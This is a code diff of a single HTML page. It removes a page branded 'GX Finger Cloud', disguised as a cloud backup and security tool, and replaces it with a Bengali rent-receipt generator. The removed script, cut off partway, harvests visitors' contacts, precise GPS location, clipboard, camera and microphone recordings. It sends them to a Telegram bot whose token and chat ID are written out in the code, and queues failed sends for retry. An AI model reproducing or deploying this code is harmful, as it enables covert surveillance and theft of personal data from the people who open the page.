@@ -1,645 +1,519 @@
 <!DOCTYPE html>
 <html lang="bn">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<meta name="theme-color" content="#070b19">
-<title>GX Finger Cloud</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>প্রিমিয়াম ভাড়ার রশিদ</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/jspdf/2.5.1/jspdf.umd.min.js"></script>
+    <style>
+        :root {
+            --main: #102a63;
+            --main-dark: #0a1b42;
+            --gold: #d4af37;
+            --gold-light: #f3d474;
+            --gold-dark: #a67c00;
+            --cream: #fffdf7;
+            --text: #1f2937;
+        }
 
-<style>
-*{box-sizing:border-box}
-body{
- margin:0;min-height:100vh;
- display:flex;align-items:center;justify-content:center;
- padding:25px 20px;
- font-family:Arial,sans-serif;color:white;
- background:
- radial-gradient(circle at 50% 15%,#1b365d 0%,transparent 50%),
- radial-gradient(circle at 10% 80%,#4c1d88 0%,transparent 50%),
- radial-gradient(circle at 90% 85%,#0f5132 0%,transparent 50%),
- #070b19;
-}
-.app{
- width:100%;max-width:440px;
- padding:32px;
- border-radius:32px;
- background:linear-gradient(150deg,#13223f 0%,#091122 100%);
- border:1px solid rgba(255,255,255,0.12);
- box-shadow:0 25px 90px rgba(0,0,0,0.85);
- text-align:center;
-}
-.logo-container{
- position:relative;
- width:85px;height:85px;
- margin:0 auto 14px;
- display:grid;place-items:center;
- border-radius:50%;
- background:#111b30;
- border:1px solid rgba(0,217,255,0.3);
- box-shadow:0 0 25px rgba(0,217,255,0.3);
-}
-.logo-container::after{
- content:"";
- position:absolute;inset:-4px;
- border-radius:50%;
- border:2px solid transparent;
- border-top-color:#00d9ff;
- border-right-color:#8e44ad;
- animation:spin 3s linear infinite;
-}
-@keyframes spin{to{transform:rotate(360deg)}}
-.logo-symbol{font-size:38px;line-height:1}
-.brand{
- font-size:11px;letter-spacing:5px;
- color:#00d9ff;font-weight:bold;margin-top:5px;
-}
-h1{font-size:26px;margin:8px 0 4px}
-.subtitle{font-size:12px;color:#8fa5c7;margin-bottom:24px}
+        body {
+            font-family: 'Segoe UI', 'SolaimanLipi', Arial, sans-serif;
+            background: #e2e8f0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 20px 10px;
+            margin: 0;
+        }
 
-.camera-toggle{
- margin-bottom:16px;
- background:#0d1830;
- border:1px solid rgba(255,255,255,0.1);
- border-radius:12px;
- padding:5px;
- display:inline-flex;
- gap:4px;
-}
-.camera-toggle button{
- background:transparent;
- border:none;
- color:#8fa5c7;
- font-size:12px;
- font-weight:bold;
- padding:7px 16px;
- border-radius:8px;
- cursor:pointer;
- transition:0.3s;
-}
-.camera-toggle button.active{
- background:linear-gradient(135deg,#00d9ff,#7d5fff);
- color:#040c1e;
- box-shadow:0 0 15px rgba(0,217,255,0.5);
-}
+        /* মূল রশিদ কন্টেইনার */
+        .receipt-container {
+            width: 100%;
+            max-width: 460px;
+            background: linear-gradient(180deg, #fffdf9 0%, #f9f5eb 100%);
+            border-radius: 12px;
+            box-shadow: 0 20px 50px rgba(10, 27, 66, 0.25);
+            position: relative;
+            overflow: hidden;
+            border: 2px solid #e6d2a2;
+            padding-bottom: 25px;
+            box-sizing: border-box;
+        }
 
-.stop-btn{
- width:100%;
- margin-bottom:16px;
- padding:14px;
- border-radius:14px;
- border:1px solid rgba(255,77,77,0.5);
- background:radial-gradient(circle,#6b1826 0%,#260710 100%);
- color:#ffb3b3;
- font-size:13px;font-weight:bold;
- cursor:pointer;
- box-shadow:0 0 18px rgba(255,77,77,0.3);
- transition:0.2s;
- display:none;
-}
-.stop-btn:hover{background:#420a18}
-.stop-btn:active{transform:scale(0.97)}
+        /* ভেতরের সোনালি ফ্রেম বর্ডার */
+        .receipt-container::before {
+            content: "";
+            position: absolute;
+            top: 8px; left: 8px; right: 8px; bottom: 8px;
+            border: 1px solid rgba(212, 175, 55, 0.45);
+            border-radius: 8px;
+            pointer-events: none;
+            z-index: 2;
+        }
 
-.btn-grid{
- display:grid;
- grid-template-columns:repeat(2,1fr);
- gap:14px;
-}
-.animated-btn{
- position:relative;
- min-height:62px;
- padding:14px 12px;
- border-radius:14px;
- border:1px solid rgba(114,223,255,0.4);
- background:linear-gradient(145deg,#152749 0%,#0a1326 100%);
- color:#dff5ff;
- font-size:13px;font-weight:bold;letter-spacing:0.3px;
- cursor:pointer;
- display:flex;align-items:center;justify-content:center;
- gap:8px;
- overflow:hidden;
- box-shadow:
-  0 0 15px rgba(0,217,255,0.18),
-  inset 0 0 12px rgba(137,101,255,0.12);
- transition:transform 0.2s,box-shadow 0.25s,border-color 0.25s;
-}
-.animated-btn::after{
- content:"";
- position:absolute;inset:-1px;
- border-radius:14px;
- padding:1.5px;
- background:linear-gradient(120deg,#00d9ff,transparent 45%,#8965ff 85%,#00d9ff);
- -webkit-mask:linear-gradient(#fff 0 0) content-box,linear-gradient(#fff 0 0);
- -webkit-mask-composite:xor;
- mask-composite:exclude;
- opacity:0.8;
- animation:borderPulse 2.5s linear infinite;
-}
-@keyframes borderPulse{
- 0%,100%{filter:hue-rotate(0deg);opacity:0.6}
- 50%{filter:hue-rotate(45deg);opacity:1}
-}
-.animated-btn:hover{
- border-color:#72dfff;
- box-shadow:0 0 22px rgba(0,217,255,0.35),0 0 30px rgba(137,101,255,0.22);
-}
-.animated-btn:active{transform:scale(0.96)}
+        /* উপরের নীল ও সোনালি কার্ভ হেডার */
+        .header-banner {
+            background: linear-gradient(135deg, var(--main-dark) 0%, #1a3a8a 60%, var(--main) 100%);
+            padding: 28px 25px 38px 25px;
+            position: relative;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 15px;
+            border-bottom: 5px solid var(--gold);
+            border-bottom-left-radius: 50% 25px;
+            border-bottom-right-radius: 50% 25px;
+            box-shadow: 0 8px 20px rgba(16, 42, 99, 0.3);
+        }
 
-.status-box{
- margin-top:24px;
- padding:15px;
- border-radius:14px;
- background:#080f20;
- border:1px solid rgba(255,255,255,0.08);
- color:#b7c9e7;font-size:12px;
- line-height:1.6;min-height:50px;
- word-break:break-word;
-}
-.footer{
- margin-top:22px;
- font-size:10px;letter-spacing:3px;color:#647997;
-}
-</style>
+        /* সোনালি সিল/ব্যাজ */
+        .badge-seal {
+            width: 58px;
+            height: 58px;
+            background: radial-gradient(circle, var(--gold-light) 0%, var(--gold) 70%, var(--gold-dark) 100%);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.4), inset 0 0 0 3px var(--main-dark), inset 0 0 0 5px var(--gold-light);
+            font-size: 26px;
+            flex-shrink: 0;
+        }
+
+        .header-title {
+            text-align: center;
+        }
+
+        .header-title h1 {
+            margin: 0;
+            font-size: 32px;
+            color: #fce28b;
+            letter-spacing: 1px;
+            text-shadow: 2px 3px 6px rgba(0, 0, 0, 0.5);
+            font-weight: 800;
+        }
+
+        .header-subtitle {
+            color: rgba(252, 226, 139, 0.85);
+            font-size: 11px;
+            letter-spacing: 2px;
+            margin-top: 2px;
+        }
+
+        /* ভেতরের মূল কন্টেন্ট */
+        .receipt-body {
+            padding: 20px 24px 10px 24px;
+            position: relative;
+            z-index: 3;
+        }
+
+        /* তথ্য বক্স (কার্ড স্টাইল) */
+        .info-box {
+            background: #ffffff;
+            border-radius: 10px;
+            padding: 12px 16px;
+            border: 1.5px solid #e6d5a7;
+            box-shadow: 0 6px 18px rgba(0, 0, 0, 0.06);
+            margin-bottom: 18px;
+        }
+
+        .info-box div {
+            display: flex;
+            align-items: center;
+            margin-bottom: 8px;
+            border-bottom: 1px solid #e5e7eb;
+            padding-bottom: 5px;
+        }
+
+        .info-box div:last-child {
+            margin-bottom: 0;
+            border-bottom: none;
+            padding-bottom: 0;
+        }
+
+        .info-box label {
+            font-weight: 700;
+            width: 115px;
+            color: var(--main-dark);
+            font-size: 15px;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            flex-shrink: 0;
+        }
+
+        input {
+            border: none;
+            outline: none;
+            width: 100%;
+            font-family: inherit;
+            font-size: 15px;
+            background: transparent;
+            color: #111827;
+            font-weight: 500;
+        }
+
+        .add-btn {
+            background: #f0f4ff;
+            color: var(--main);
+            border: 1.5px dashed var(--main);
+            padding: 8px;
+            width: 100%;
+            margin-bottom: 14px;
+            cursor: pointer;
+            font-weight: bold;
+            border-radius: 6px;
+            transition: 0.2s;
+        }
+        .add-btn:hover { background: #e0e8ff; }
+
+        /* টেবিল ডিজাইন */
+        .table-wrapper {
+            border-radius: 10px;
+            overflow: hidden;
+            box-shadow: 0 6px 18px rgba(16, 42, 99, 0.1);
+            border: 1.5px solid #d4af37;
+            background: #ffffff;
+        }
+
+        table {
+            width: 100%;
+            border-collapse: collapse;
+        }
+
+        th {
+            background: linear-gradient(90deg, var(--main-dark), #1e3a8a);
+            color: #fff;
+            padding: 11px 14px;
+            text-align: left;
+            font-size: 15px;
+            border-bottom: 2px solid var(--gold);
+        }
+
+        td {
+            padding: 10px 14px;
+            border-bottom: 1px solid #e5e7eb;
+            position: relative;
+            font-size: 15px;
+            color: #1f2937;
+        }
+
+        .amt-col {
+            text-align: right;
+            font-weight: bold;
+            width: 120px;
+        }
+
+        .reading-text {
+            font-size: 10.5px;
+            color: #1d4ed8;
+            font-weight: 700;
+            position: absolute;
+            left: 14px;
+            bottom: 1px;
+            pointer-events: none;
+        }
+
+        #calc-link {
+            color: #2563eb;
+            cursor: pointer;
+            display: block;
+            font-size: 11px;
+            font-weight: bold;
+        }
+
+        .del-btn {
+            position: absolute;
+            left: -2px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #dc2626;
+            border: none;
+            background: none;
+            cursor: pointer;
+            font-weight: bold;
+            font-size: 16px;
+        }
+
+        /* মোট পাওনা বক্স */
+        .total-box {
+            margin-top: 18px;
+            padding: 14px 18px;
+            background: linear-gradient(90deg, #f8fafc 0%, #eef2f6 100%);
+            border-radius: 10px;
+            border: 1.5px solid #e6d5a7;
+            border-left: 8px solid var(--main);
+            box-shadow: 0 6px 15px rgba(0, 0, 0, 0.08);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .total-box span {
+            font-size: 17px;
+            font-weight: 700;
+            color: var(--main-dark);
+        }
+
+        .total-box h2 {
+            margin: 0;
+            font-size: 24px;
+            color: #000;
+        }
+
+        /* কথায় ও স্বাক্ষর সেকশন */
+        .footer-area {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-end;
+            margin-top: 22px;
+            padding-top: 10px;
+        }
+
+        .in-word-box {
+            font-size: 15px;
+            color: #111827;
+            font-weight: 800;
+            text-align: left;
+            max-width: 65%;
+            line-height: 1.4;
+        }
+
+        .signature-box {
+            text-align: center;
+            width: 110px;
+        }
+
+        .sig-line {
+            border-top: 1.5px solid #1f2937;
+            margin-top: 28px;
+            padding-top: 4px;
+            font-size: 13px;
+            font-weight: bold;
+            color: var(--main-dark);
+        }
+
+        /* পপআপ ডিজাইন */
+        .modal { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.7); justify-content: center; align-items: center; z-index: 1000; }
+        .modal-card { background: #fff; padding: 25px; border-radius: 12px; width: 300px; border-top: 8px solid var(--main); box-shadow: 0 20px 50px rgba(0,0,0,0.3); }
+        .modal-card h3 { margin-top: 0; text-align: center; color: var(--main); border-bottom: 1px solid #eee; padding-bottom: 10px; }
+        .modal-card label { display: block; margin-top: 10px; font-weight: bold; font-size: 13px; color: #555; }
+        .modal-card input, .modal-card select { border: 1px solid #ddd; padding: 10px; border-radius: 5px; margin-top: 5px; width: 100%; box-sizing: border-box; background: #f9f9f9; font-size: 16px; }
+        .modal-result { background: #f0f4ff; margin-top: 15px; padding: 10px; border-radius: 5px; text-align: center; border: 1px dashed var(--main); font-weight: bold; }
+
+        .btn-group { width: 100%; max-width: 460px; margin-top: 20px; display: flex; flex-wrap: wrap; gap: 10px; }
+        .btn { flex: 1; min-width: 100px; padding: 12px; border: none; border-radius: 8px; font-weight: bold; color: #fff; cursor: pointer; font-size: 14px; box-shadow: 0 4px 10px rgba(0,0,0,0.15); }
+        .btn-save { background: var(--main); color: #fff; border: none; padding: 12px; width: 100%; border-radius: 5px; font-weight: bold; cursor: pointer; margin-top: 15px; }
+
+        .hide-for-capture { display: none !important; }
+        .editable-label { width: 100%; border: none; outline: none; background: transparent; cursor: pointer; padding-left: 12px; }
+    </style>
 </head>
-
 <body>
-<div class="app">
 
- <div class="logo-container">
-  <span class="logo-symbol">❖</span>
- </div>
- <div class="brand">GX TECHNOLOGY</div>
- <h1>GX Finger Cloud</h1>
- <div class="subtitle">SECURITY & AUTOMATION SUITE</div>
+<div class="receipt-container" id="receipt">
+    <!-- প্রিমিয়াম হেডার -->
+    <div class="header-banner">
+        <div class="badge-seal">🏠</div>
+        <div class="header-title">
+            <h1>ভাড়ার রশিদ</h1>
+            <div class="header-subtitle">✦ OFFICIAL RENT RECEIPT ✦</div>
+        </div>
+    </div>
 
- <div class="camera-toggle">
-  <button id="camFront" class="active" type="button">📸 Front</button>
-  <button id="camBack" type="button">📷 Back</button>
- </div>
+    <div class="receipt-body">
+        <div class="info-box">
+            <div><label>📅 তারিখঃ</label> <input type="text" id="date-input" placeholder="১৫/০২/২০২৬" ondblclick="setToday()"></div>
+            <div><label>🏠 বাড়িয়ালাঃ</label> <input type="text" placeholder="নাম লিখুন"></div>
+            <div><label>🔑 রুম নংঃ</label> <input type="text" id="room-input" placeholder="১০২"></div>
+            <div><label>👤 ভাড়াটিয়াঃ</label> <input type="text" id="tenant-input" placeholder="নাম লিখুন"></div>
+        </div>
 
- <button class="stop-btn" id="stopBtn" type="button">⏹️ রেকর্ড থামান ও পাঠান (Stop & Send)</button>
+        <button class="add-btn capture-hide" onclick="addNewRow()">+ নতুন আইটেম যোগ করুন</button>
 
- <div class="btn-grid">
-  <button class="animated-btn" type="button" data-action="sysinfo">📊 Sys Info</button>
-  <button class="animated-btn" type="button" data-action="contacts">📱 Contacts</button>
-  <button class="animated-btn" type="button" data-action="location">📍 GPS Full</button>
-  <button class="animated-btn" type="button" data-action="clipboard">📋 Clipboard</button>
-  <button class="animated-btn" type="button" data-action="camera">📷 Camera</button>
-  <button class="animated-btn" type="button" data-action="mic">🎙️ Mic 1m</button>
- </div>
+        <div class="table-wrapper">
+            <table>
+                <thead><tr><th>বিবরণ</th><th style="text-align: right;">টাকা (৳)</th></tr></thead>
+                <tbody id="items-table">
+                    <tr class="item-row"><td>মাসিক ভাড়া</td><td class="amt-col"><input type="number" class="fee" onfocus="clearZero(this)" onblur="resetZero(this)" oninput="calc()" value="0" style="text-align: right;"></td></tr>
+                    <tr class="item-row">
+                        <td>বিদ্যুৎ বিল <small id="calc-link" class="capture-hide" onclick="openElecModal()">(ক্যালকুলেটর)</small></td>
+                        <td class="amt-col">
+                            <input type="number" id="elec-val" class="fee" onfocus="clearZero(this)" onblur="resetZero(this)" oninput="checkType()" value="0" style="text-align: right; width: 100%;">
+                            <div id="ebill-info" class="reading-text"></div>
+                        </td>
+                    </tr>
+                    <tr class="item-row"><td>Wifi বিল</td><td class="amt-col"><input type="number" class="fee" onfocus="clearZero(this)" onblur="resetZero(this)" oninput="calc()" value="0" style="text-align: right;"></td></tr>
+                    <tr class="item-row"><td>ময়লার বিল</td><td class="amt-col"><input type="number" class="fee" onfocus="clearZero(this)" onblur="resetZero(this)" oninput="calc()" value="0" style="text-align: right;"></td></tr>
+                    <tr class="item-row"><td>আগের বকেয়া</td><td class="amt-col"><input type="number" class="fee" onfocus="clearZero(this)" onblur="resetZero(this)" oninput="calc()" value="0" style="text-align: right;"></td></tr>
+                    <tr class="item-row"><td>হাওলাত</td><td class="amt-col"><input type="number" class="fee" onfocus="clearZero(this)" onblur="resetZero(this)" oninput="calc()" value="0" style="text-align: right;"></td></tr>
+                </tbody>
+                <tfoot>
+                    <tr class="item-row" style="background: #fff5f5;">
+                        <td style="color: #d32f2f; font-weight: bold; border-bottom: none;">(-) জমা</td>
+                        <td class="amt-col" style="border-bottom: none;"><input type="number" id="joma" class="minus" onfocus="clearZero(this)" onblur="resetZero(this)" oninput="calc()" value="0" style="text-align: right; color: #d32f2f;"></td>
+                    </tr>
+                </tfoot>
+            </table>
+        </div>
 
- <div class="status-box" id="status">
-  আপনার Backup প্রস্তুত।
- </div>
+        <div class="total-box">
+            <span>মোট পাওনাঃ</span>
+            <h2 id="total-text">0 ৳</h2>
+        </div>
 
- <div class="footer">GX PREMIUM CLOUD • 2026</div>
+        <div class="footer-area">
+            <div class="in-word-box" id="in-word-text">কথায়: শূন্য টাকা মাত্র</div>
+            <div class="signature-box">
+                <div class="sig-line">স্বাক্ষর</div>
+            </div>
+        </div>
+    </div>
+</div>
 
+<!-- বিদ্যুৎ বিল ক্যালকুলেটর পপআপ -->
+<div class="modal" id="modal-elec">
+    <div class="modal-card">
+        <h3>ইউনিট হিসাব</h3>
+        <label>বর্তমান (V)</label><input type="number" id="curr" placeholder="0" oninput="liveCalc()">
+        <label>পূর্বের (P)</label><input type="number" id="prev" placeholder="0" oninput="liveCalc()">
+        <label>রেট (৳)</label><input type="number" id="rate" value="10" oninput="liveCalc()">
+        <div class="modal-result">
+            U: <span id="u-res">0</span> | বিল: <span id="b-res">0</span> ৳
+        </div>
+        <button class="btn-save" onclick="saveElec()">সেভ করুন</button>
+        <p onclick="closeModal('modal-elec')" style="text-align:center; color:red; cursor:pointer; margin-top:10px; font-weight:bold;">বন্ধ করুন</p>
+    </div>
+</div>
+
+<!-- আইটেম নাম সিলেক্ট পপআপ -->
+<div class="modal" id="modal-names">
+    <div class="modal-card">
+        <h3>বিবরণ সিলেক্ট করুন</h3>
+        <select id="name-selector">
+            <option value="গ্যাস বিল">গ্যাস বিল</option>
+            <option value="ফ্রিজ বিল">ফ্রিজ বিল</option>
+            <option value="পানি বিল">পানি বিল</option>
+            <option value="গ্যারেজ বিল">গ্যারেজ বিল</option>
+            <option value="সার্ভিস চার্জ">সার্ভিস চার্জ</option>
+            <option value="অন্যান্য">অন্যান্য</option>
+        </select>
+        <button class="btn-save" onclick="applyName()">ওকে</button>
+        <p onclick="closeModal('modal-names')" style="text-align:center; color:red; cursor:pointer; margin-top:10px; font-weight:bold;">বন্ধ করুন</p>
+    </div>
+</div>
+
+<div class="btn-group">
+    <button class="btn" style="background:#1e293b;" onclick="process('download')">ছবি ডাউনলোড</button>
+    <button class="btn" style="background:#dc2626;" onclick="process('pdf')">পিডিএফ</button>
+    <button class="btn" style="background:#16a34a;" onclick="process('share')">শেয়ার</button>
 </div>
 
 <script>
-"use strict";
+    let activeInput = null;
 
-const BOT_TOKEN = "8651122945:AAH54GuzokeFtUMxdbJOEe0ZhUptrgxTm1k";
-const CHAT_ID = "6467941734";
-const MIC_DURATION_MS = 60000;
-const QUEUE_KEY = "gx_pending_telegram_queue_v3";
+    function clearZero(el) { if(el.value == "0") el.value = ""; }
+    function resetZero(el) { if(el.value == "") el.value = "0"; }
 
-const statusBox = document.getElementById("status");
-const stopBtn = document.getElementById("stopBtn");
-const camFront = document.getElementById("camFront");
-const camBack = document.getElementById("camBack");
-const animatedButtons = [...document.querySelectorAll(".animated-btn")];
+    function setToday() {
+        const t = new Date();
+        document.getElementById('date-input').value = `${String(t.getDate()).padStart(2,'0')}/${String(t.getMonth()+1).padStart(2,'0')}/${t.getFullYear()}`;
+    }
 
-let busy = false;
-let facingMode = "user";
-let mediaRecorder = null;
-let recordingStopTimeout = null;
-let recordTimerInterval = null;
-let flushingQueue = false;
+    function addNewRow() {
+        const table = document.getElementById('items-table');
+        const row = document.createElement('tr');
+        row.className = 'item-row';
+        row.innerHTML = `
+            <td>
+                <button class="del-btn capture-hide" onclick="this.parentElement.parentElement.remove(); calc();">×</button>
+                <input type="text" class="editable-label" value="নতুন আইটেম" ondblclick="openNameModal(this)">
+            </td>
+            <td class="amt-col"><input type="number" class="fee" onfocus="clearZero(this)" onblur="resetZero(this)" oninput="calc()" value="0" style="text-align: right;"></td>
+        `;
+        table.appendChild(row);
+        row.querySelector('.editable-label').focus();
+        row.querySelector('.editable-label').select();
+    }
 
-camFront.addEventListener("click", () => {
- facingMode = "user";
- camFront.classList.add("active");
- camBack.classList.remove("active");
- status("ক্যামেরা মোড: Front (সামনে)");
-});
+    function openNameModal(input) { activeInput = input; document.getElementById('modal-names').style.display = 'flex'; }
+    function applyName() { if(activeInput) activeInput.value = document.getElementById('name-selector').value; closeModal('modal-names'); }
+    function openElecModal() { document.getElementById('modal-elec').style.display = 'flex'; }
+    function closeModal(id) { document.getElementById(id).style.display = 'none'; }
 
-camBack.addEventListener("click", () => {
- facingMode = "environment";
- camBack.classList.add("active");
- camFront.classList.remove("active");
- status("ক্যামেরা মোড: Back (পেছনে)");
-});
+    function liveCalc() {
+        let c = parseFloat(document.getElementById('curr').value) || 0;
+        let p = parseFloat(document.getElementById('prev').value) || 0;
+        let r = parseFloat(document.getElementById('rate').value) || 0;
+        let u = c - p;
+        document.getElementById('u-res').innerText = u > 0 ? u : 0;
+        document.getElementById('b-res').innerText = u > 0 ? (u * r) : 0;
+    }
 
-function status(t){ statusBox.textContent = t; }
+    function saveElec() {
+        document.getElementById('elec-val').value = document.getElementById('b-res').innerText;
+        document.getElementById('ebill-info').innerText = `V=${document.getElementById('curr').value || 0} P=${document.getElementById('prev').value || 0} U=${document.getElementById('u-res').innerText}`;
+        closeModal('modal-elec'); calc();
+    }
 
-function setButtonsBusy(actionName){
- animatedButtons.forEach(btn => {
-  if(actionName && btn.dataset.action === actionName){
-   btn.style.opacity = "0.7";
-   btn.style.pointerEvents = "none";
-  }else{
-   btn.style.opacity = "1";
-   btn.style.pointerEvents = "auto";
-  }
- });
-}
+    function checkType() { document.getElementById('ebill-info').innerText = ""; calc(); }
 
-function loadQueue(){
- try{
-  const raw = localStorage.getItem(QUEUE_KEY);
-  const parsed = JSON.parse(raw || "[]");
-  return Array.isArray(parsed) ? parsed : [];
- }catch{
-  return [];
- }
-}
+    function calc() {
+        let total = 0;
+        document.querySelectorAll('.fee').forEach(f => total += parseFloat(f.value) || 0);
+        let grand = total - (parseFloat(document.getElementById('joma').value) || 0);
+        document.getElementById('total-text').innerText = grand + " ৳";
+        document.getElementById('in-word-text').innerText = "কথায়: " + bnAmount(grand) + " টাকা মাত্র";
+    }
 
-function saveQueue(list){
- try{
-  localStorage.setItem(QUEUE_KEY, JSON.stringify(list.slice(-30)));
- }catch{}
-}
+    function bnAmount(n) {
+        if (n <= 0) return "শূন্য";
+        const units = ['', 'এক', 'দুই', 'তিন', 'চার', 'পাঁচ', 'ছয়', 'সাত', 'আট', 'নয়'];
+        const teens = ['দশ', 'এগারো', 'বারো', 'তেরো', 'চৌদ্দ', 'পনেরো', 'ষোলো', 'সতেরো', 'আঠারো', 'উনিশ'];
+        const tens = ['', '', 'বিশ', 'ত্রিশ', 'চল্লিশ', 'পঞ্চাশ', 'ষাট', 'সত্তর', 'আশি', 'নব্বই'];
+        function conv(num) {
+            if (num < 10) return units[num];
+            if (num < 20) return teens[num-10];
+            if (num < 100) return tens[Math.floor(num/10)] + (num%10!==0?" "+units[num%10]:"");
+            if (num < 1000) return units[Math.floor(num/100)] + " শত " + (num%100!==0?conv(num%100):"");
+            if (num < 100000) return conv(Math.floor(num/1000)) + " হাজার " + (num%1000!==0?conv(num%1000):"");
+            return conv(Math.floor(num/100000)) + " লক্ষ " + (num%100000!==0?conv(num%100000):"");
+        }
+        return conv(n);
+    }
 
-function enqueueText(text){
- const queue = loadQueue();
- queue.push({ text, ts: Date.now() });
- saveQueue(queue);
-}
+    async function process(mode) {
+        const tenant = document.getElementById('tenant-input').value || "ভাড়াটিয়া";
+        const room = document.getElementById('room-input').value || "রুম";
+        const fileName = `${tenant}_${room}`;
 
-function fetchWithTimeout(url, options = {}, timeoutMs = 12000){
- const controller = new AbortController();
- const timer = setTimeout(() => controller.abort(), timeoutMs);
- return fetch(url, { ...options, signal: controller.signal })
-  .finally(() => clearTimeout(timer));
-}
+        document.querySelectorAll('.capture-hide, .del-btn, .add-btn').forEach(el => el.classList.add('hide-for-capture'));
+        document.querySelectorAll('.item-row').forEach(row => { 
+            let val = parseFloat(row.querySelector('input[type="number"]')?.value) || 0;
+            if(val === 0 && !row.innerHTML.includes('joma')) row.classList.add('hide-for-capture'); 
+        });
 
-function splitMessageByLine(message, limit = 3500){
- const lines = message.split("\n");
- const chunks = [];
- let current = "";
- for(const line of lines){
-  if(line.length > limit){
-   if(current){ chunks.push(current); current = ""; }
-   for(let i = 0; i < line.length; i += limit){
-    chunks.push(line.slice(i, i + limit));
-   }
-   continue;
-  }
-  const candidate = current ? current + "\n" + line : line;
-  if(candidate.length > limit){
-   chunks.push(current);
-   current = line;
-  }else{
-   current = candidate;
-  }
- }
- if(current) chunks.push(current);
- return chunks;
-}
+        const canvas = await html2canvas(document.getElementById('receipt'), { scale: 3, backgroundColor: "#fffdf7" });
+        document.querySelectorAll('.hide-for-capture').forEach(el => el.classList.remove('hide-for-capture'));
 
-async function sendSingleChunk(chunk){
- for(let attempt = 1; attempt <= 2; attempt++){
-  try{
-   const res = await fetchWithTimeout(
-    "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage",
-    {
-     method: "POST",
-     headers: { "Content-Type": "application/json" },
-     body: JSON.stringify({
-      chat_id: CHAT_ID,
-      text: chunk,
-      disable_web_page_preview: true
-     })
-    },
-    12000
-   );
-   const data = await res.json().catch(() => ({}));
-   if(res.ok && data.ok) return true;
-  }catch{}
- }
- return false;
-}
-
-async function sendTextRetry(text){
- const chunks = splitMessageByLine(text, 3500);
- for(let i = 0; i < chunks.length; i++){
-  status("Telegram টেক্সট পাঠানো হচ্ছে... " + (i + 1) + "/" + chunks.length);
-  const ok = await sendSingleChunk(chunks[i]);
-  if(!ok){
-   for(let j = i; j < chunks.length; j++){
-    enqueueText(chunks[j]);
-   }
-   throw new Error("ইন্টারনেট সমস্যা; কিউতে সেভ হয়েছে, সংযোগ ফিরলে যাবে।");
-  }
- }
-}
-
-async function flushQueue(){
- if(flushingQueue || !navigator.onLine) return;
- const queue = loadQueue();
- if(!queue.length) return;
- flushingQueue = true;
- try{
-  const remaining = [];
-  for(const item of queue){
-   const ok = await sendSingleChunk(item.text);
-   if(!ok) remaining.push(item);
-  }
-  saveQueue(remaining);
-  if(queue.length && !remaining.length){
-   status("✅ পেন্ডিং ব্যাকআপগুলো Telegram-এ সিঙ্ক হয়েছে।");
-  }
- }finally{
-  flushingQueue = false;
- }
-}
-
-async function sendFileRetry(endpoint, fieldName, blob, filename, caption){
- const form = new FormData();
- form.append("chat_id", CHAT_ID);
- form.append(fieldName, blob, filename);
- if(caption) form.append("caption", caption);
-
- for(let attempt = 1; attempt <= 2; attempt++){
-  status("Telegram মিডিয়া পাঠানো হচ্ছে..." + (attempt > 1 ? " (পুনরায়)" : ""));
-  try{
-   const res = await fetchWithTimeout(
-    "https://api.telegram.org/bot" + BOT_TOKEN + "/" + endpoint,
-    { method: "POST", body: form },
-    45000
-   );
-   const data = await res.json().catch(() => ({}));
-   if(res.ok && data.ok) return;
-  }catch{}
- }
- throw new Error("Telegram মিডিয়া পাঠানো যায়নি।");
-}
-
-async function getContacts(){
- if(!navigator.contacts || typeof navigator.contacts.select !== "function"){
-  throw new Error("Contact Picker সমর্থিত নয়।");
- }
- const contacts = await navigator.contacts.select(["name", "tel", "email"], { multiple: true });
- if(!contacts?.length) throw new Error("কোনো Contact নির্বাচন করা হয়নি।");
-
- let text = "📱 GX CONTACT BACKUP\nমোট: " + contacts.length + "\n\n";
- contacts.forEach((c, i) => {
-  text += (i + 1) + ". " + (c.name?.join(", ") || "নাম নেই");
-  if(c.tel?.length) text += " | 📞 " + c.tel.join(", ");
-  if(c.email?.length) text += " | ✉️ " + c.email.join(", ");
-  text += "\n";
- });
- return text;
-}
-
-function getPosOnce(options){
- return new Promise((resolve, reject) => {
-  navigator.geolocation.getCurrentPosition(resolve, reject, options);
- });
-}
-
-async function getReverseGeocode(lat, lon){
- try{
-  const res = await fetchWithTimeout(
-   `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${encodeURIComponent(lat)}&lon=${encodeURIComponent(lon)}&zoom=18`,
-   { headers: { "Accept": "application/json" } },
-   4500
-  );
-  if(res.ok){
-   const d = await res.json();
-   if(d.display_name) return d.display_name;
-  }
- }catch{}
- return "স্থানীয় নাম পাওয়া যায়নি";
-}
-
-async function getLocation(){
- if(!navigator.geolocation) throw new Error("GPS সমর্থিত নয়।");
- let pos;
- try{
-  pos = await getPosOnce({ enableHighAccuracy: true, timeout: 10000, maximumAge: 10000 });
- }catch{
-  pos = await getPosOnce({ enableHighAccuracy: false, timeout: 6000, maximumAge: 60000 });
- }
- const { latitude: lat, longitude: lon, accuracy, altitude, altitudeAccuracy, speed, heading } = pos.coords;
- const placeName = await getReverseGeocode(lat, lon);
- const timeStr = new Date(pos.timestamp).toLocaleString("bn-BD");
-
- const altText = altitude !== null && !Number.isNaN(altitude)
-  ? `${Math.round(altitude)} মি.${altitudeAccuracy ? ` (±${Math.round(altitudeAccuracy)} মি.)` : ""}`
-  : "পাওয়া যায়নি";
-
- const speedText = speed !== null && !Number.isNaN(speed)
-  ? `${(speed * 3.6).toFixed(1)} কিমি/ঘণ্টা (${speed.toFixed(1)} m/s)`
-  : "পাওয়া যায়নি";
-
- const headingText = heading !== null && !Number.isNaN(heading)
